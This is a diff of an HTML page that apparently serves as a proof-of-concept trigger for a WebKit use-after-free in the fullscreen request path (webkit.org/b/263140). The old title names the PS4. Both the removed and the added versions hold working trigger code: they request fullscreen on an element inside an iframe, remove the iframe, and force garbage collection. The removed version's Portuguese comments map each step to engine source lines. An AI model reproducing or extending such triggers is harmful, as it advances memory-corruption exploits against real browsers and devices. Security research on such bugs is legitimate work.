@@ -1,66 +1,86 @@
 <!DOCTYPE html>
 <html>
 <head>
-<title>FullscreenManager UAF — PS4</title>
+<meta charset="utf-8">
+<title>633fbf1 Catch + removeChild + GC</title>
 </head>
 <body>
-
-<p>webkit.org/b/263140 — FullscreenManager::requestFullscreenForElement UAF</p>
-<button id="btn">Run (user gesture required)</button>
-<pre id="log"></pre>
-
+<button id="runBtn">Trigger Req -> removeChild -> catch GC</button>
+<pre id="out"></pre>
 <script>
-function log(s) {
-    document.getElementById('log').textContent += s + '\n';
-}
+(function () {
+  var out = document.getElementById("out");
 
-// GC sem GCController
-function gc() {
-    for (var i = 0; i < 10; i++) {
-        try {
-            var f = document.createElement('iframe');
-            document.body.appendChild(f);
-            document.body.removeChild(f);
-        } catch(e) {}
+  function log(msg) {
+    out.textContent += msg + "\n";
+  }
+
+  function gc() {
+    function gcRec(n) {
+      if (n < 1)
+        return {};
+      var temp = { i: "ab" + i + (i / 100000) };
+      temp += "foo";
+      gcRec(n - 1);
     }
-    var bufs = [];
-    for (var i = 0; i < 30; i++) {
-        try { bufs.push(new ArrayBuffer(1024 * 1024 * 2)); }
-        catch(e) { break; }
+    for (var i = 0; i < 10000; i++)
+      gcRec(10);
+  }
+
+  function runProbe() {
+    out.textContent = "";
+    var frame = document.createElement("iframe");
+    frame.width = "120";
+    frame.height = "120";
+    document.body.appendChild(frame);
+
+    var doc = frame.contentDocument;
+    var div = (doc && doc.body) ? doc.body.appendChild(doc.createElement("div")) : null;
+    var target = div || frame;
+
+    var p = null;
+    try {
+      p = target.requestFullscreen();
+      log("requestFullscreen called");
+    } catch (e) {
+      log("requestFullscreen throw: " + e);
     }
-    bufs = null;
-}
 
-// Substitui runWithKeyDown do teste original — botão provê o gesto de usuário
-// necessário para consumeTransientActivation() em requestFullscreenForElement L113
-document.getElementById('btn').onclick = function() {
-    log('--- run ---');
+    if (frame && frame.parentNode) {
+      frame.parentNode.removeChild(frame);
+      log("iframe removed");
+    }
 
-    var iframe = document.body.appendChild(document.createElement('iframe'));
-    var div = iframe.contentDocument.body.appendChild(document.createElement('div'));
+    if (p && typeof p.catch === "function") {
+      p.catch(function (err) {
+        var t0 = Date.now();
+        log("catch entered: " + (err && err.name ? err.name : err));
 
-    // requestFullscreen() enfileira Task-A com DeferredPromise no contentDoc.eventLoop()
-    div.requestFullscreen().catch(function(error) {
-        // Roda após promise->reject() em failedPreflights L91
-        log('catch: ' + error);
-    });
+        frame = null;
+        doc = null;
+        div = null;
+        target = null;
+        p = null;
 
-    var contentDocument = iframe.contentDocument;
-
-    // Desconecta div → Task-A vai encontrar isConnected()==false → failedPreflights()
-    document.body.removeChild(iframe);
-
-    setTimeout(function() {
-        // webkitCancelFullScreen: zera m_pendingFullscreenElement / m_pendingPromise
-        contentDocument.webkitCancelFullScreen();
-
-        // Substitui GCController.collect() do teste original
         gc();
+        log("gc in catch done (" + (Date.now() - t0) + " ms)");
+      });
+    } else {
+      frame = null;
+      doc = null;
+      div = null;
+      target = null;
+      log("no promise returned");
+    }
 
-        log('done');
-    }, 0);
-};
+    frame = null;
+    doc = null;
+    div = null;
+    target = null;
+  }
+
+  document.getElementById("runBtn").addEventListener("click", runProbe);
+})();
 </script>
-
 </body>
 </html>
